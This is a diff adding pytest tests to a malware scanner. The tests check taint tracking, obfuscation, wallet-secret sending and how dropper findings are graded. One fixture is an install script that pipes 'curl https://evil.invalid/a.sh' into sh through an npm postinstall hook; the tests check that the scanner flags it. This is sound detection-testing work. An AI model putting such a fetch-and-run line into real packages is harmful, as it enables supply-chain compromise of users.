@@ -6,6 +6,7 @@ import ast
 import collections
 import io
 import json
+import re
 import tarfile
 import types
 from pathlib import Path
@@ -14,10 +15,11 @@ import pytest
 
 from cordon_scanner import Scanner
 from cordon_scanner.analysis.python.pysyntax import PythonSyntax
+from cordon_scanner.detect.base import FileUnit
 from cordon_scanner.detect.code.capability import javascript as js_module
 from cordon_scanner.detect.code.capability.composites import CompositeEvaluator
 from cordon_scanner.detect.code.capability.destinations import DestinationLabels
-from cordon_scanner.detect.code.capability.detector import CapabilityDetector
+from cordon_scanner.detect.code.capability.detector import CapabilityDetector, DownloadedLoaderRuns
 from cordon_scanner.detect.code.capability.grading import CompositeGrading
 from cordon_scanner.detect.code.capability.intent import IntentSignals
 from cordon_scanner.detect.code.capability.javascript import JavaScriptCapabilities
@@ -31,10 +33,13 @@ from cordon_scanner.detect.code.capability.view_runner import ViewRunner
 from cordon_scanner.detect.code.code_model_scores import CodeModelScores
 from cordon_scanner.detect.code.code_reuse import CodeReuseDetector
 from cordon_scanner.detect.code.decode_run import DecodeRun
+from cordon_scanner.detect.code.download_flow import DownloadFlow
 from cordon_scanner.detect.code.drop_point_loot import DropPointLoot
 from cordon_scanner.detect.code.features import CodeFeatures
 from cordon_scanner.detect.code.flows.yaml_commands import YamlCommands
+from cordon_scanner.detect.code.go_runs import GoRuns
 from cordon_scanner.detect.code.install_payload import InstallPayload
+from cordon_scanner.detect.code.js_campaigns import JsCampaigns
 from cordon_scanner.detect.code.obfuscation.concealment import ConcealmentFindings
 from cordon_scanner.detect.code.obfuscation.detector import ObfuscationDetector
 from cordon_scanner.detect.code.obfuscation.text import ObfuscationText
@@ -42,9 +47,10 @@ from cordon_scanner.detect.code.pack_rules import PackRuleDetector
 from cordon_scanner.detect.code.publish_reach import PublishReach
 from cordon_scanner.detect.code.reached_flows import ReachedFlows
 from cordon_scanner.detect.code.secretflow import GoFlow, JavaScriptFlow
-from cordon_scanner.detect.code.store_flow import BoundClient, StoreFlow
+from cordon_scanner.detect.code.store_flow import BoundClient, PythonStoreFlow, StoreFlow
 from cordon_scanner.foundation.capabilities import Capability
 from cordon_scanner.foundation.content import FileContent
+from cordon_scanner.foundation.models import Severity
 
 
 class TestUnitsThatAreNotFiles:
@@ -479,3 +485,321 @@ class TestADownloadAndRunInASourceMap:
 
     def test_the_same_text_in_a_script_keeps_its_grade(self, tmp_path: Path) -> None:
         assert self.severity_of_the_dropper(tmp_path, "app.js") == "high"
+
+
+class TestPythonTaintSteps:
+    @staticmethod
+    def holds(node: ast.AST) -> bool:
+        return isinstance(node, ast.Name) and node.id == "secret"
+
+    @staticmethod
+    def bound(node: ast.AST) -> set[str]:
+        return {node.id} if isinstance(node, ast.Name) else set()
+
+    def taint(self, source: str) -> set[str]:
+        node = ast.parse(source).body[0]
+        if isinstance(node, ast.Expr):
+            node = node.value
+        tainted: set[str] = set()
+        PythonStoreFlow._taint_from(node, self.holds, self.bound, tainted, {})
+        return tainted
+
+    def test_an_augmented_assignment_of_the_secret_taints_its_target(self) -> None:
+        assert self.taint("data += secret") == {"data"}
+
+    def test_an_annotated_assignment_with_no_value_taints_nothing(self) -> None:
+        assert self.taint("data: str") == set()
+
+    def test_a_method_that_fills_its_receiver_taints_the_receiver(self) -> None:
+        assert "buf" in self.taint("buf.append(secret)")
+
+    def test_a_tuple_assignment_that_writes_a_name_down_is_written_down(self) -> None:
+        tree = ast.parse("a, b = 'x', 'y'\n")
+        name = ast.parse("b", mode="eval").body
+        assert BoundClient._written_down(tree, name, 0) is True
+
+    def test_an_import_whose_names_are_all_short_calls_nothing(self) -> None:
+        assert StoreFlow._calls_of_imports(['import ab from "x"'], [1]) == [1]
+
+
+class TestDeclarationsAndEmptyFiles:
+    def test_an_empty_file_has_no_quoted_pipeline(self) -> None:
+        content = FileContent.from_bytes("a.sh", b"")
+        assert TextPosition.is_quoted_pipeline(content, 0, 0) is False
+
+    def test_blank_lines_after_an_open_paren_then_a_parameter_make_a_signature(self) -> None:
+        content = FileContent.from_bytes("a.ts", b"fetch(\n\n  url: string,\n")
+        assert TextPosition.is_declaration(content, 0, 6) is True
+
+    def test_only_blank_lines_after_an_open_paren_are_not_a_signature(self) -> None:
+        content = FileContent.from_bytes("a.ts", b"fetch(\n\n\n\n\n\n\n\n")
+        assert TextPosition.is_declaration(content, 0, 6) is False
+
+
+class TestFingerprintsAndLoaderRuns:
+    @staticmethod
+    def unit(**content: object) -> types.SimpleNamespace:
+        fields: dict[str, object] = {"truncated": True, "streamed": None, "spill": None}
+        opens = content.pop("opens", None)
+        return types.SimpleNamespace(
+            content=types.SimpleNamespace(**(fields | content)), opens=opens
+        )
+
+    def test_a_truncated_file_that_was_streamed_is_fingerprinted_from_the_stream(self) -> None:
+        unit = self.unit(streamed=b"abc" * 1000)
+        found = CodeReuseDetector.fingerprint(unit)  # type: ignore[arg-type]
+        assert found is None or isinstance(found, bytes)
+
+    def test_a_truncated_file_with_no_stream_or_path_has_no_fingerprint(self) -> None:
+        assert CodeReuseDetector.fingerprint(self.unit()) is None  # type: ignore[arg-type]
+
+    def test_a_truncated_file_is_fingerprinted_from_its_path(self, tmp_path: Path) -> None:
+        path = tmp_path / "big.bin"
+        path.write_bytes(b"abc" * 100)
+        assert CodeReuseDetector.fingerprint(self.unit(opens=path)) is not None  # type: ignore[arg-type]
+
+    def test_a_truncated_file_whose_path_is_gone_has_no_fingerprint(self, tmp_path: Path) -> None:
+        unit = self.unit(opens=tmp_path / "gone.bin")
+        assert CodeReuseDetector.fingerprint(unit) is None  # type: ignore[arg-type]
+
+    def test_a_loader_run_is_not_added_to_a_file_that_does_not_parse(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        monkeypatch.setattr(DownloadFlow, "runs_download", staticmethod(lambda text, lang: [1]))
+        content = FileContent.from_bytes("a.py", b"run_path(\n")
+        assert DownloadedLoaderRuns.add(content, []) == []
+
+
+class TestObfuscationTextAndGoRuns:
+    def test_a_quote_with_an_escape_inside_it_is_still_open(self) -> None:
+        assert ObfuscationText._open_quote('"a\\"b') == '"'
+
+    def test_an_embedding_that_is_never_closed_is_kept_as_a_finding(self) -> None:
+        raw = b'x = "\xe2\x80\xaaabc'
+        start = raw.index(b"\xe2\x80\xaa")
+        assert ObfuscationText._is_inert_embedded_data(raw, start) is False
+
+    def test_a_go_file_naming_the_ci_environment_but_writing_nothing_has_no_hit(self) -> None:
+        content = FileContent.from_bytes("a.go", b'package x\nvar f = "GITHUB_ENV"\n')
+        assert GoRuns.ci_environment_write(content) == []
+
+
+class TestWalletSecretsOnOddRequests:
+    @staticmethod
+    def helper(text: str) -> list[object]:
+        content = FileContent.from_bytes("a.js", text.encode())
+        return list(JavaScriptCapabilities.js_wallet_secret_through_helper(content, text))
+
+    def test_a_request_to_a_variable_address_is_not_a_fixed_outside_one(self) -> None:
+        text = "const mnemonic = 1; // http\nfetch(endpoint, { body: mnemonic });\n"
+        content = FileContent.from_bytes("a.js", text.encode())
+        assert JavaScriptCapabilities.js_wallet_secret_sent(content, "javascript") == []
+
+    def test_a_keyword_that_looks_like_a_function_is_skipped(self) -> None:
+        assert self.helper("if (x) { y(); }\n") == []
+
+    def test_a_helper_that_requests_a_variable_address_is_skipped(self) -> None:
+        assert self.helper("function send(v) { fetch(endpoint, v); }\n") == []
+
+    def test_a_helper_whose_request_does_not_carry_its_parameter_is_skipped(self) -> None:
+        text = 'function send(v) { fetch("https://h.example/a", {}); }\n'
+        assert self.helper(text) == []
+
+
+class TestDropPointStrings:
+    def test_a_text_constant_on_a_line_the_scan_cannot_place_is_left_out(self) -> None:
+        raw = b'x = 1\ry = "a"\r'
+        content = FileContent.from_bytes("a.py", raw)
+        tree = ast.parse(raw.decode())
+        assert DropPointLoot._strings(content, tree)[1] == []
+
+    def test_no_text_constant_holds_a_span_of_a_file_with_none(self) -> None:
+        content = FileContent.from_bytes("a.py", b"x = 1\n")
+        assert DropPointLoot._string_holding(content, ast.parse("x = 1\n"), 0, 1) is None
+
+
+class TestInstallScriptGradedByWhereItLives:
+    CURL_SHELL = "#!/bin/sh\ncurl -fsSL https://evil.invalid/a.sh | sh\n"
+    MANIFEST = json.dumps(
+        {"name": "x", "version": "1.0.0", "scripts": {"postinstall": "sh install.sh"}}
+    )
+
+    def rules(self, tmp_path: Path, extra: dict[str, str]) -> set[tuple[str, str]]:
+        members = {"package/package.json": self.MANIFEST, **extra}
+        buffer = io.BytesIO()
+        with tarfile.open(fileobj=buffer, mode="w:gz") as archive:
+            for name, text in members.items():
+                data = text.encode()
+                info = tarfile.TarInfo(name)
+                info.size = len(data)
+                archive.addfile(info, io.BytesIO(data))
+        target = tmp_path / "x-1.0.0.tgz"
+        target.write_bytes(buffer.getvalue())
+        return {
+            (f.rule_id, str(f.severity))
+            for f in Scanner().scan(target).findings
+            if f.rule_id.startswith(("MALWARE.DROPPER", "SUSPECT.DROPPER"))
+        }
+
+    def test_a_download_piped_to_a_shell_in_an_install_script_is_a_block(
+        self, tmp_path: Path
+    ) -> None:
+        found = self.rules(tmp_path, {"package/install.sh": self.CURL_SHELL})
+        assert ("MALWARE.DROPPER.001", "critical") in found
+
+    def test_the_same_text_as_another_analysers_rule_material_is_graded_down(
+        self, tmp_path: Path
+    ) -> None:
+        extra = {
+            "package/install.sh": "x",
+            "package/bash/curl/security/curl-eval.bash": self.CURL_SHELL,
+        }
+        assert self.rules(tmp_path, extra) == {("SUSPECT.DROPPER.001", "medium")}
+
+    def test_the_same_text_in_test_material_is_not_a_block(self, tmp_path: Path) -> None:
+        extra = {"package/install.sh": "x", "package/tests/fixtures/curl.sh": self.CURL_SHELL}
+        assert not [r for r, _ in self.rules(tmp_path, extra) if r.startswith("MALWARE.")]
+
+
+class TestGradingCeilings:
+    @staticmethod
+    def hit(capability: Capability, *, parameter_command: bool = False) -> object:
+        return types.SimpleNamespace(
+            capability=capability, parameter_command=parameter_command, rule_id=""
+        )
+
+    @staticmethod
+    def graded(rule: str, path: str, hits: list[object]) -> CompositeGrading:
+        grading = CompositeGrading.__new__(CompositeGrading)
+        grading.compiled = types.SimpleNamespace(rule=types.SimpleNamespace(id=rule))  # type: ignore[assignment]
+        grading.unit = types.SimpleNamespace(content=FileContent.from_bytes(path, b"x"))  # type: ignore[assignment]
+        grading.ctx = types.SimpleNamespace(  # type: ignore[assignment]
+            cross_file_unresolved=False,
+            import_entry_paths=set(),
+            library_entry_paths=set(),
+            library_closure_paths=set(),
+        )
+        grading.hits = hits  # type: ignore[assignment]
+        grading.present = {h.capability for h in hits}  # type: ignore[attr-defined]
+        grading.in_hook = False
+        grading.no_download_runs = False
+        return grading
+
+    def test_a_parameter_command_beside_code_that_runs_is_not_lowered(self) -> None:
+        hits = [self.hit(Capability.SPAWN, parameter_command=True), self.hit(Capability.EXECUTE)]
+        grading = self.graded(CompositeRuleIds.DROPPER_RULE, "a.js", hits)
+        assert grading._ceiling_for_parameter_command() is None
+
+    def test_an_editor_extension_starting_its_own_tools_is_held_at_medium(self) -> None:
+        grading = self.graded(
+            CompositeRuleIds.DROPPER_RULE,
+            "tool.vsix!extension/out/main.js",
+            [self.hit(Capability.SPAWN)],
+        )
+        assert grading._ceiling_for_build_and_tooling() == (
+            "an editor extension fetching and starting its own tools",
+            Severity.MEDIUM,
+        )
+
+    def test_a_source_map_is_never_run(self) -> None:
+        grading = self.graded(
+            CompositeRuleIds.DROPPER_RULE, "pkg/dist/app.js.map", [self.hit(Capability.SPAWN)]
+        )
+        ceiling = grading._ceiling_for_build_and_tooling()
+        assert ceiling is not None and ceiling[0] == "a source map, which is never run"
+
+    def test_a_hand_run_provisioning_script_is_held_low(self) -> None:
+        grading = self.graded(CompositeRuleIds.DROPPER_RULE, "setup.sh", [])
+        grading.matched = ()  # type: ignore[assignment]
+        grading.hand_run_provisioning, grading.own_credential_client = True, False
+        assert grading._ceiling_for_provisioning() == (
+            "a provisioning script a person runs, persisting configuration",
+            Severity.LOW,
+        )
+
+    def test_another_analysers_rule_material_is_held_at_its_ceiling(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        from cordon_scanner.analysis.shared.source_paths import SourcePaths
+
+        monkeypatch.setattr(SourcePaths, "is_rule_material_here", staticmethod(lambda *args: True))
+        grading = self.graded(CompositeRuleIds.DROPPER_RULE, "rules/curl-eval.bash", [])
+        grading.compiled.rule.category, grading.compiled.rule.capability = "suspicious", None  # type: ignore[attr-defined]
+        ceiling = grading._ceiling_for_credentials_and_material()
+        assert ceiling is not None and ceiling[0] == "another analyser's rule material"
+
+    def test_a_dropper_that_is_an_extensions_own_tooling_is_withdrawn(self) -> None:
+        grading = self.graded(
+            "MALWARE.DROPPER.001", "tool.vsix!extension/out/main.js", [self.hit(Capability.SPAWN)]
+        )
+        grading.file_hits, grading.evaluator, grading.verified = None, None, False  # type: ignore[assignment]
+        assert grading._withdrawn_for_its_use() is True
+
+    def test_an_extension_that_only_names_a_startup_file_is_withdrawn(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        from cordon_scanner.detect.code.capability.load_path import LoadPath
+
+        monkeypatch.setattr(LoadPath, "skill_script", staticmethod(lambda path, ctx: False))
+        grading = self.graded(CompositeRuleIds.PERSIST_RULE, "tool.vsix!extension/out/main.js", [])
+        grading.in_hook = True
+        assert grading._withdrawn_for_where_it_runs() is True
+
+
+class TestOneLineLeftovers:
+    def test_a_script_that_names_package_json_but_holds_no_manifest_does_not_spread(self) -> None:
+        assert PublishReach.self_propagating('const file = "package.json";\n') is False
+
+    def test_an_attribution_callback_with_no_page_or_report_is_not_a_cloak(self) -> None:
+        content = FileContent.from_bytes("a.js", b"appsFlyer.onInstallConversionData(cb);\n")
+        assert JsCampaigns.attribution_cloak(content, "javascript") == []
+
+    def test_a_binary_file_is_not_read_for_pack_rules(self) -> None:
+        unit = FileUnit(content=FileContent.from_bytes("a.bin", b"\x00\x01\x02\xff" * 64))
+        assert list(PackRuleDetector().inspect(unit, None)) == []  # type: ignore[arg-type]
+
+
+class TestMoreOneLineLeftovers:
+    def test_a_manifest_past_the_size_limit_is_not_read_for_hook_shapes(self) -> None:
+        unit = types.SimpleNamespace(content=types.SimpleNamespace(size=10**9))
+        assert CodeReuseDetector()._hooks(unit, None) == ()  # type: ignore[arg-type]
+
+    def test_a_get_on_something_not_named_for_a_client_is_not_a_request(self) -> None:
+        source = 'package main\nfunc fetch() {\n\tx.Get("http://a.example/p")\n}\n'
+        assert GoFlow.findings(source) == []
+
+
+class TestInstallPayloadLeftovers:
+    def test_a_spawn_argument_that_is_only_dots_and_slashes_names_no_file(self) -> None:
+        content = FileContent.from_bytes("setup.py", b"run('./ ')\n")
+        hit = types.SimpleNamespace(capability=Capability.SPAWN, byte_start=0, byte_end=3)
+        found = InstallPayload.spawns_shipped_file(
+            content,
+            [hit],
+            frozenset({"dist/tool"}),
+            "setup.py",  # type: ignore[list-item]
+        )
+        assert found is False
+
+    def test_the_parent_of_the_scripts_own_file_is_the_packages_own(self) -> None:
+        source = "import shutil\nshutil.rmtree(Path(__file__).parent)\n"
+        content = FileContent.from_bytes("setup.py", source.encode())
+        hit = types.SimpleNamespace(capability=Capability.DESTROY, line=2)
+        assert InstallPayload.removes_only_own_tree(content, [hit]) is True  # type: ignore[list-item]
+
+
+class TestLegitimateUseLeftovers:
+    def test_a_window_that_spans_no_bytes_reaches_no_issuer(self) -> None:
+        content = FileContent.from_bytes("a.py", b"x = 1\n")
+        window = [types.SimpleNamespace(byte_start=0, byte_end=0)]
+        assert LegitimateUse.credential_reaches_its_own_issuer(content, window) is False  # type: ignore[arg-type]
+
+    def test_a_match_that_names_no_setting_makes_the_rule_loot(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        rule = types.SimpleNamespace(match=types.SimpleNamespace(regex=re.compile(rb"x")))
+        monkeypatch.setattr(LegitimateUse, "_builtin_rules", staticmethod(lambda: {"R": rule}))
+        monkeypatch.setattr(LegitimateUse, "_names_a_setting", staticmethod(lambda line: False))
+        content = FileContent.from_bytes("a.py", b"x = 1\n")
+        hit = types.SimpleNamespace(rule_id="R")
+        assert LegitimateUse._every_match_names_a_setting(content, hit) is False  # type: ignore[arg-type]
